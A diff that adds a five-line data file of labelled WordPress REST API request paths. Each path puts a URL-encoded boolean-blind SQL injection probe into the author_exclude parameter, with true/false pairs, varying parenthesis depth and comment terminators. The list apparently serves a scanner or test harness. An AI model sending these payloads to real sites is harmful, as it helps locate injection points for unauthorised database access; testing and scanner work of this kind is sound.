@@ -1,0 +1,5 @@
+p2t	/wp/v2/posts/999999?author_exclude=0))%20AND%20(1%3D1)--%20-
+p2f	/wp/v2/posts/999999?author_exclude=0))%20AND%20(1%3D2)--%20-
+p3t	/wp/v2/posts/999999?author_exclude=0)))%20AND%20(1%3D1)--%20-
+cmt1	/wp/v2/posts/999999?author_exclude=0)%20AND%20(1%3D1)%23
+cmt2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(1%3D2)%23
